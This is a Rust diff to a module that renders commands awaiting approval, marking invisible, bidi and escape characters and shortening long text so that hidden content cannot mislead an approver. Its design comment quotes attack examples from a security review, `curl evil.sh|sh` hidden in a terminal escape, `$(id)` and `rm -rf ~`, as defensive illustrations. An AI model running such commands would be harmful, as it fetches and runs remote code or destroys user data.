@@ -9,7 +9,7 @@
 //! Approve/deny RPC payloads and clipboard copy always use the untouched original text from
 //! `ChatState`; this module produces display projections only.
 //!
-//! CDXC:SessionChat 2026-11-29 WHY: Three rules a security review of the first version asked for, which the code below must keep. (1) A marker stands for characters that draw nothing or move the cursor, and for nothing else: every printable character of the original stays ordinary text, so an escape sequence is marked at its ESC only (`ESC ] ;curl evil.sh|sh; BEL` used to draw the command inside the marker's chip, and `ESC [ ; $(id)` split `$(id)` across chip and text). (2) Nothing a command can type looks like a marker or a gap: the two brackets every marker and gap is written in (U+27E8, U+27E9) are themselves marked when they come from the text. (3) Shortening never lets blank space or invisible characters stand in for an end: blank characters and markers at the very end are counted in a gap of their own and the end shown is the last drawn text that is there (`echo ok`, `rm -rf ~`, then seven blank lines used to show an empty end, and about 46 alternating zero-width characters, which a run's count does not collapse, filled the end and pushed the real end into the gap). (4) Where gxserver cut the text before it reached the chat, its count line is a gap of its own that no command can type, and the gap around it counts what gxserver left out too (a 100,047 character command showed "2832 characters hidden" while 98,847 were hidden).
+//! CDXC:SessionChat 2026-11-29 WHY: Three rules a security review of the first version asked for, which the code below must keep. (1) A marker stands for characters that draw nothing or move the cursor, and for nothing else: every printable character of the original stays ordinary text, so an escape sequence is marked at its ESC only (`ESC ] ;curl evil.sh|sh; BEL` used to draw the command inside the marker's chip, and `ESC [ ; $(id)` split `$(id)` across chip and text). (2) Nothing a command can type looks like a marker or a gap: the two brackets every marker and gap is written in (U+27E8, U+27E9) are themselves marked when they come from the text. (3) Shortening never lets blank space or invisible characters stand in for an end: blank characters and markers at the very end are counted in a gap of their own and the end shown is the last drawn text that is there (`echo ok`, `rm -rf ~`, then seven blank lines used to show an empty end, and about 46 alternating zero-width characters, which a run's count does not collapse, filled the end and pushed the real end into the gap). (4) Where gxserver cut the text before it reached the chat, or wrote a note into it, its line is a gap of its own in gxserver's words that no command can type, and the gap around it counts what gxserver left out too (a 100,047 character command showed "2832 characters hidden" while 98,847 were hidden; a panel's count line read as a typed command line). (5) The phone's quick approval card keeps Allow one tap away (Q183), so it draws a compact view that fits without scrolling: start, counted gap and real end (`compact`). (6) The full view draws at most `FULL_MAX_MARKERS` markers and counts the rest in a gap, so a megabyte of alternating invisible characters cannot make a document twenty times its size.
 
 use serde::{Deserialize, Serialize};
 use serde_json::{json, Value};
@@ -37,6 +37,46 @@ const TAIL_LINES: usize = 6;
 /// A single-line middle shorter than this is not worth a gap.
 const MIN_OMITTED_CHARS: usize = 24;
 
+/// When and how text is shortened: above `max_chars` characters or `max_lines` lines, to its start
+/// and end.
+struct Budget {
+    max_chars: usize,
+    max_lines: usize,
+    head_chars: usize,
+    tail_chars: usize,
+    head_lines: usize,
+    tail_lines: usize,
+}
+
+/// The cards' shortened view.
+const SHORT: Budget = Budget {
+    max_chars: SHORTEN_MAX_CHARS,
+    max_lines: SHORTEN_MAX_LINES,
+    head_chars: HEAD_CHARS,
+    tail_chars: TAIL_CHARS,
+    head_lines: HEAD_LINES,
+    tail_lines: TAIL_LINES,
+};
+
+/// The phone's quick approval card (`compact`): about eight lines of a phone's width, so its
+/// start, gap and real end show above Allow without scrolling.
+const COMPACT: Budget = Budget {
+    max_chars: 240,
+    max_lines: 6,
+    head_chars: 90,
+    tail_chars: 110,
+    head_lines: 2,
+    tail_lines: 3,
+};
+
+/// The most markers the full view draws; past them the middle is one counted gap.
+const FULL_MAX_MARKERS: usize = 2_000;
+
+/// A count of characters that cannot overflow, whatever a client was sent.
+fn total(counts: impl Iterator<Item = usize>) -> usize {
+    counts.fold(0, usize::saturating_add)
+}
+
 fn is_zero(value: &usize) -> bool {
     *value == 0
 }
@@ -57,6 +97,10 @@ pub struct ApprovalDisplay {
     /// Start + gap + end spans when shortened; absent when the full text is shown directly.
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub short: Option<Vec<ApprovalTextSpan>>,
+    /// A smaller start + gap + end, for the phone's quick approval card; absent when the full text
+    /// already fits it (or the text is never shortened).
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub compact: Option<Vec<ApprovalTextSpan>>,
     /// Full text with every hidden/bidi/control/escape character replaced by a `"marker"` span.
     pub full: Vec<ApprovalTextSpan>,
     /// True when at least one hidden/bidi/control/escape character was replaced.
@@ -112,8 +156,9 @@ struct Token {
     /// How many original characters this piece stands for (a run of one marker counts them all;
     /// for gxserver's cut, the characters it left out).
     orig_chars: usize,
-    /// gxserver's own cut of the text ([`ServerCut`]): drawn as a gap, never as text.
-    cut: bool,
+    /// gxserver's own line in the text ([`ServerCut`]), in its words: drawn as a gap, never as
+    /// text.
+    cut: Option<String>,
 }
 
 impl Token {
@@ -122,12 +167,12 @@ impl Token {
     }
 
     fn is_newline(&self) -> bool {
-        self.marker.is_none() && !self.cut && self.ch == '\n'
+        self.marker.is_none() && self.cut.is_none() && self.ch == '\n'
     }
 
     /// A space, tab or line break: text that draws nothing.
     fn is_blank(&self) -> bool {
-        self.marker.is_none() && !self.cut && matches!(self.ch, ' ' | '\t' | '\n')
+        self.marker.is_none() && self.cut.is_none() && matches!(self.ch, ' ' | '\t' | '\n')
     }
 
     fn text(ch: char) -> Self {
@@ -135,13 +180,13 @@ impl Token {
             ch,
             marker: None,
             orig_chars: 1,
-            cut: false,
+            cut: None,
         }
     }
 
     /// How many characters it takes on screen.
     fn drawn_chars(&self) -> usize {
-        if self.cut || self.marker.is_some() {
+        if self.cut.is_some() || self.marker.is_some() {
             self.display().chars().count()
         } else {
             1
@@ -149,8 +194,8 @@ impl Token {
     }
 
     fn display(&self) -> String {
-        if self.cut {
-            return marker("\u{2026} left out by the computer \u{2026}");
+        if let Some(words) = &self.cut {
+            return marker(words);
         }
         match &self.marker {
             // A run of the same marker is one marker with its count, so a flood of one invisible
@@ -168,7 +213,7 @@ impl Token {
 /// replacing every hidden, bidi, control, unusual-space and escape character with a labelled
 /// marker, and optionally shortening very long text to start + `⟨… N characters hidden …⟩` + end.
 pub fn inspect(raw: &str, shorten: bool) -> ApprovalDisplay {
-    inspect_tier(raw, shorten, Tier::Code, None)
+    inspect_tier(raw, shorten, Tier::Code, &[])
 }
 
 /// Where gxserver cut a text before it reached the chat: the line it put in place of what it left
@@ -202,53 +247,88 @@ impl ServerCut {
         })
     }
 
+    /// The lines gxserver wrote into a panel's command (`approvalCommandCuts` on a terminal
+    /// notice: a count of what it left out, a note that the start is not on the screen), at their
+    /// places in `approvalCommand` as sent.
+    pub fn of_approval_command(notice: &Value) -> Vec<Self> {
+        notice
+            .get("approvalCommandCuts")
+            .and_then(Value::as_array)
+            .map(|cuts| {
+                cuts.iter()
+                    .filter_map(|cut| Self::read(cut, "at", "omittedChars"))
+                    .collect()
+            })
+            .unwrap_or_default()
+    }
+
+    /// `cuts` in the text once its first `by` characters are dropped.
+    pub fn shifted(cuts: &[Self], by: usize) -> Vec<Self> {
+        cuts.iter()
+            .filter_map(|cut| {
+                Some(ServerCut {
+                    at: cut.at.checked_sub(by)?,
+                    ..*cut
+                })
+            })
+            .collect()
+    }
+
     fn read(value: &Value, at: &str, omitted: &str) -> Option<Self> {
         let at = usize::try_from(value.get(at)?.as_u64()?).ok()?;
         let omitted_chars = value
             .get(omitted)
             .and_then(Value::as_u64)
-            .and_then(|count| usize::try_from(count).ok())
-            .unwrap_or(0);
+            .map_or(0, |count| usize::try_from(count).unwrap_or(usize::MAX));
         Some(ServerCut { at, omitted_chars })
     }
 }
 
-/// [`inspect`] for text gxserver may have cut ([`ServerCut`]): its count line becomes a gap that
-/// no command can type, and a shortened view's gap counts what gxserver left out as well.
-pub fn inspect_cut(raw: &str, shorten: bool, cut: Option<ServerCut>) -> ApprovalDisplay {
-    inspect_tier(raw, shorten, Tier::Code, cut)
+/// [`inspect`] for text gxserver may have cut or written into ([`ServerCut`]): each of its lines
+/// becomes a gap in its own words that no command can type, and a shortened view's gap counts what
+/// gxserver left out as well.
+pub fn inspect_cut(raw: &str, shorten: bool, cuts: &[ServerCut]) -> ApprovalDisplay {
+    inspect_tier(raw, shorten, Tier::Code, cuts)
 }
 
 /// The line under a command that says gxserver left part of it out, or `None` when it did not or
 /// counted lines (the permission card says those itself).
-pub fn server_cut_note(cut: Option<ServerCut>) -> Option<String> {
-    let cut = cut.filter(|cut| cut.omitted_chars > 0)?;
-    Some(format!(
-        "The computer left out {}. Copy gives the shortened text.",
-        count_words(cut.omitted_chars, "character", "characters")
-    ))
+pub fn server_cut_note(cuts: &[ServerCut]) -> Option<String> {
+    let omitted = total(cuts.iter().map(|cut| cut.omitted_chars));
+    (omitted > 0).then(|| {
+        format!(
+            "The computer left out {}. Copy gives the shortened text.",
+            count_words(omitted, "character", "characters")
+        )
+    })
 }
 
 /// Inspects `raw` text an agent wrote about what it asks (a title, a reason, where it comes
 /// from): the markers that can hide or reorder text, never shortened.
 pub fn inspect_prose(raw: &str) -> ApprovalDisplay {
-    inspect_tier(raw, false, Tier::Prose, None)
+    inspect_tier(raw, false, Tier::Prose, &[])
 }
 
-fn inspect_tier(raw: &str, shorten: bool, tier: Tier, cut: Option<ServerCut>) -> ApprovalDisplay {
-    let tokens = tokenize(raw, tier, cut);
-    let hidden_count: usize = tokens
-        .iter()
-        .filter(|t| t.is_marker())
-        .map(|t| t.orig_chars)
-        .sum();
-    let full = merge_tokens(&tokens);
+fn inspect_tier(raw: &str, shorten: bool, tier: Tier, cuts: &[ServerCut]) -> ApprovalDisplay {
+    let tokens = tokenize(raw, tier, cuts);
+    let hidden_count = total(
+        tokens
+            .iter()
+            .filter(|t| t.is_marker())
+            .map(|t| t.orig_chars),
+    );
+    let full = full_spans(&tokens);
     let full_text = flatten_spans(&full);
 
     let (short, omitted_chars) = if shorten {
-        shorten_tokens(&tokens)
+        shorten_tokens(&tokens, &SHORT)
     } else {
         (None, 0)
+    };
+    let compact = if shorten {
+        shorten_tokens(&tokens, &COMPACT).0
+    } else {
+        None
     };
     let preview_text = short
         .as_deref()
@@ -257,6 +337,7 @@ fn inspect_tier(raw: &str, shorten: bool, tier: Tier, cut: Option<ServerCut>) ->
 
     ApprovalDisplay {
         short,
+        compact,
         full,
         has_hidden: hidden_count > 0,
         hidden_count,
@@ -272,7 +353,7 @@ pub fn plain_visible(raw: &str) -> String {
     if !raw.chars().any(needs_a_look) {
         return raw.to_string();
     }
-    inspect_tier(raw, false, Tier::Code, None).full_text
+    inspect_tier(raw, false, Tier::Code, &[]).full_text
 }
 
 /// [`plain_visible`] for text an agent wrote about what it asks ([`inspect_prose`]).
@@ -280,7 +361,14 @@ pub fn plain_visible_prose(raw: &str) -> String {
     if !raw.chars().any(needs_a_look) {
         return raw.to_string();
     }
-    inspect_tier(raw, false, Tier::Prose, None).full_text
+    inspect_tier(raw, false, Tier::Prose, &[]).full_text
+}
+
+/// Whether a character draws nothing a person can read in a command: a space, tab or line break,
+/// or one the pass marks. gxserver chooses the end it keeps of a long command from the text before
+/// such characters (server/src/session_chat_approval_cut.rs), as the shortened view does here.
+pub fn draws_nothing(ch: char) -> bool {
+    matches!(ch, ' ' | '\t' | '\n') || (needs_a_look(ch) && marker_name(ch).is_some())
 }
 
 /// Whether a character could be marked at all: anything outside printable ASCII, tab and newline.
@@ -338,7 +426,7 @@ fn flatten_spans(spans: &[ApprovalTextSpan]) -> String {
 fn merge_tokens(tokens: &[Token]) -> Vec<ApprovalTextSpan> {
     let mut spans: Vec<ApprovalTextSpan> = Vec::new();
     for token in tokens {
-        if token.cut {
+        if token.cut.is_some() {
             push_gap_span(&mut spans, token.display());
         } else if token.is_marker() {
             spans.push(ApprovalTextSpan {
@@ -352,6 +440,40 @@ fn merge_tokens(tokens: &[Token]) -> Vec<ApprovalTextSpan> {
                 kind: SPAN_TEXT.to_string(),
                 text: token.ch.to_string(),
             });
+        }
+    }
+    spans
+}
+
+/// `tokens` as spans, with at most [`FULL_MAX_MARKERS`] markers: past them, the middle is one
+/// counted gap between the first and the last half of them.
+fn full_spans(tokens: &[Token]) -> Vec<ApprovalTextSpan> {
+    let markers = tokens.iter().filter(|t| t.is_marker()).count();
+    if markers <= FULL_MAX_MARKERS {
+        return merge_tokens(tokens);
+    }
+    let keep = FULL_MAX_MARKERS / 2;
+    let marker_at = |nth: usize| {
+        tokens
+            .iter()
+            .enumerate()
+            .filter(|(_, t)| t.is_marker())
+            .nth(nth)
+            .map(|(index, _)| index)
+    };
+    let head_end = marker_at(keep).unwrap_or(tokens.len());
+    let tail_start = marker_at(markers - keep)
+        .unwrap_or(tokens.len())
+        .max(head_end);
+    let mut spans = merge_tokens(&tokens[..head_end]);
+    push_text_span(&mut spans, " ");
+    push_gap_span(&mut spans, middle_gap_label(&tokens[head_end..tail_start]));
+    push_text_span(&mut spans, " ");
+    for span in merge_tokens(&tokens[tail_start..]) {
+        if span.kind == SPAN_TEXT {
+            push_text_span(&mut spans, &span.text);
+        } else {
+            spans.push(span);
         }
     }
     spans
@@ -385,12 +507,13 @@ fn count_words(count: usize, one: &str, many: &str) -> String {
 /// The gap that stands for the hidden middle. Written in the marker brackets, which text cannot
 /// contain unmarked, so a command cannot spell a gap of its own.
 fn middle_gap_label(omitted: &[Token]) -> String {
-    let chars: usize = omitted.iter().map(|t| t.orig_chars).sum();
-    let hidden: usize = omitted
-        .iter()
-        .filter(|t| t.is_marker())
-        .map(|t| t.orig_chars)
-        .sum();
+    let chars = total(omitted.iter().map(|t| t.orig_chars));
+    let hidden = total(
+        omitted
+            .iter()
+            .filter(|t| t.is_marker())
+            .map(|t| t.orig_chars),
+    );
     let chars = count_words(chars, "character", "characters");
     if hidden > 0 {
         marker(&format!(
@@ -405,11 +528,12 @@ fn middle_gap_label(omitted: &[Token]) -> String {
 fn trailing_gap_label(trailing: &[Token]) -> String {
     let lines = trailing.iter().filter(|t| t.is_newline()).count();
     let blanks = trailing.iter().filter(|t| t.is_blank()).count();
-    let hidden: usize = trailing
-        .iter()
-        .filter(|t| t.is_marker())
-        .map(|t| t.orig_chars)
-        .sum();
+    let hidden = total(
+        trailing
+            .iter()
+            .filter(|t| t.is_marker())
+            .map(|t| t.orig_chars),
+    );
     let mut words = Vec::new();
     if lines > 0 {
         words.push(count_words(lines, "blank line", "blank lines"));
@@ -433,9 +557,9 @@ fn line_count(tokens: &[Token]) -> usize {
     tokens.iter().filter(|t| t.is_newline()).count() + 1
 }
 
-fn shorten_tokens(tokens: &[Token]) -> (Option<Vec<ApprovalTextSpan>>, usize) {
-    let total_chars: usize = tokens.iter().map(|t| t.orig_chars).sum();
-    if total_chars <= SHORTEN_MAX_CHARS && line_count(tokens) <= SHORTEN_MAX_LINES {
+fn shorten_tokens(tokens: &[Token], budget: &Budget) -> (Option<Vec<ApprovalTextSpan>>, usize) {
+    let total_chars = total(tokens.iter().map(|t| t.orig_chars));
+    if total_chars <= budget.max_chars && line_count(tokens) <= budget.max_lines {
         return (None, 0);
     }
 
@@ -451,18 +575,18 @@ fn shorten_tokens(tokens: &[Token]) -> (Option<Vec<ApprovalTextSpan>>, usize) {
         content_end = tokens.len();
     }
     let (body, trailing) = tokens.split_at(content_end);
-    let trailing_chars: usize = trailing.iter().map(|t| t.orig_chars).sum();
+    let trailing_chars = total(trailing.iter().map(|t| t.orig_chars));
     let finish = |mut spans: Vec<ApprovalTextSpan>, omitted: usize| {
         if !trailing.is_empty() {
             push_text_span(&mut spans, "\n");
             push_gap_span(&mut spans, trailing_gap_label(trailing));
         }
-        (Some(spans), omitted + trailing_chars)
+        (Some(spans), omitted.saturating_add(trailing_chars))
     };
 
-    let body_chars: usize = body.iter().map(|t| t.orig_chars).sum();
+    let body_chars = total(body.iter().map(|t| t.orig_chars));
     let body_lines = line_count(body);
-    if body_chars <= SHORTEN_MAX_CHARS && body_lines <= SHORTEN_MAX_LINES {
+    if body_chars <= budget.max_chars && body_lines <= budget.max_lines {
         return if trailing.is_empty() {
             (None, 0)
         } else {
@@ -470,7 +594,7 @@ fn shorten_tokens(tokens: &[Token]) -> (Option<Vec<ApprovalTextSpan>>, usize) {
         };
     }
 
-    let multiline_cut = body_lines > SHORTEN_MAX_LINES;
+    let multiline_cut = body_lines > budget.max_lines;
 
     // The start: up to HEAD_CHARS drawn characters (and HEAD_LINES lines when cutting by lines).
     let mut head_end = 0usize;
@@ -479,11 +603,11 @@ fn shorten_tokens(tokens: &[Token]) -> (Option<Vec<ApprovalTextSpan>>, usize) {
     let mut head_cut_at_line = false;
     while head_end < body.len() {
         let token = &body[head_end];
-        if multiline_cut && token.is_newline() && head_lines >= HEAD_LINES {
+        if multiline_cut && token.is_newline() && head_lines >= budget.head_lines {
             head_cut_at_line = true;
             break;
         }
-        if head_end > 0 && head_chars + token.drawn_chars() > HEAD_CHARS {
+        if head_end > 0 && head_chars + token.drawn_chars() > budget.head_chars {
             break;
         }
         head_chars += token.drawn_chars();
@@ -500,11 +624,11 @@ fn shorten_tokens(tokens: &[Token]) -> (Option<Vec<ApprovalTextSpan>>, usize) {
     let mut tail_cut_at_line = false;
     while tail_start > head_end {
         let token = &body[tail_start - 1];
-        if multiline_cut && token.is_newline() && tail_lines >= TAIL_LINES {
+        if multiline_cut && token.is_newline() && tail_lines >= budget.tail_lines {
             tail_cut_at_line = true;
             break;
         }
-        if tail_start < body.len() && tail_chars + token.drawn_chars() > TAIL_CHARS {
+        if tail_start < body.len() && tail_chars + token.drawn_chars() > budget.tail_chars {
             break;
         }
         tail_chars += token.drawn_chars();
@@ -515,13 +639,14 @@ fn shorten_tokens(tokens: &[Token]) -> (Option<Vec<ApprovalTextSpan>>, usize) {
     }
 
     let omitted = &body[head_end..tail_start];
-    let omitted_chars: usize = omitted.iter().map(|t| t.orig_chars).sum();
+    let omitted_chars = total(omitted.iter().map(|t| t.orig_chars));
     // What opening the whole text shows: gxserver's cut stays a gap there too.
-    let revealed_chars: usize = omitted
-        .iter()
-        .filter(|t| !t.cut)
-        .map(|t| t.orig_chars)
-        .sum();
+    let revealed_chars = total(
+        omitted
+            .iter()
+            .filter(|t| t.cut.is_none())
+            .map(|t| t.orig_chars),
+    );
     if omitted_chars == 0 || (!multiline_cut && omitted_chars < MIN_OMITTED_CHARS) {
         return if trailing.is_empty() {
             (None, 0)
@@ -568,10 +693,10 @@ fn shorten_tokens(tokens: &[Token]) -> (Option<Vec<ApprovalTextSpan>>, usize) {
     finish(spans, revealed_chars)
 }
 
-/// The character range of gxserver's count line in `chars`, when `cut` points at one: it starts
-/// with `…`, ends with `…` before the next line break, and sits on a line of its own.
-fn cut_range(chars: &[char], cut: Option<ServerCut>) -> Option<(usize, usize)> {
-    let at = cut?.at;
+/// The character range of gxserver's line in `chars`, when `cut` points at one: it starts with
+/// `…`, ends with `…` before the next line break, and sits on a line of its own.
+fn cut_range(chars: &[char], cut: ServerCut) -> Option<(usize, usize)> {
+    let at = cut.at;
     if chars.get(at) != Some(&'\u{2026}') || (at > 0 && chars[at - 1] != '\n') {
         return None;
     }
@@ -582,21 +707,39 @@ fn cut_range(chars: &[char], cut: Option<ServerCut>) -> Option<(usize, usize)> {
     (end > at + 1 && chars[end - 1] == '\u{2026}').then_some((at, end))
 }
 
-fn tokenize(raw: &str, tier: Tier, cut: Option<ServerCut>) -> Vec<Token> {
+fn tokenize(raw: &str, tier: Tier, cuts: &[ServerCut]) -> Vec<Token> {
     let chars: Vec<char> = raw.chars().collect();
     let mut tokens: Vec<Token> = Vec::with_capacity(chars.len());
-    let cut_range = cut_range(&chars, cut);
+    let mut cut_ranges: Vec<(usize, usize, usize)> = cuts
+        .iter()
+        .filter_map(|&cut| {
+            cut_range(&chars, cut).map(|(start, end)| (start, end, cut.omitted_chars))
+        })
+        .collect();
+    cut_ranges.sort_unstable();
+    cut_ranges.dedup_by_key(|(start, _, _)| *start);
+    let mut next_cut = cut_ranges.iter().peekable();
+    let mut skip_until = 0usize;
     for (index, &ch) in chars.iter().enumerate() {
-        if let Some((start, end)) = cut_range {
+        if index < skip_until {
+            continue;
+        }
+        // A line that starts inside one already drawn as a gap is not one of its own.
+        while next_cut.peek().is_some_and(|(start, _, _)| *start < index) {
+            next_cut.next();
+        }
+        if let Some(&&(start, end, omitted_chars)) = next_cut.peek() {
             if index == start {
+                next_cut.next();
+                // gxserver's own words, with anything a font draws as nothing written out.
+                let words: String = chars[start..end].iter().collect();
                 tokens.push(Token {
                     ch,
                     marker: None,
-                    orig_chars: cut.map_or(0, |cut| cut.omitted_chars),
-                    cut: true,
+                    orig_chars: omitted_chars,
+                    cut: Some(plain_visible(&words)),
                 });
-            }
-            if (start..end).contains(&index) {
+                skip_until = end;
                 continue;
             }
         }
@@ -617,7 +760,7 @@ fn tokenize(raw: &str, tier: Tier, cut: Option<ServerCut>) -> Vec<Token> {
                     ch,
                     marker: Some(name),
                     orig_chars: 1,
-                    cut: false,
+                    cut: None,
                 }),
             },
             None => tokens.push(Token::text(ch)),
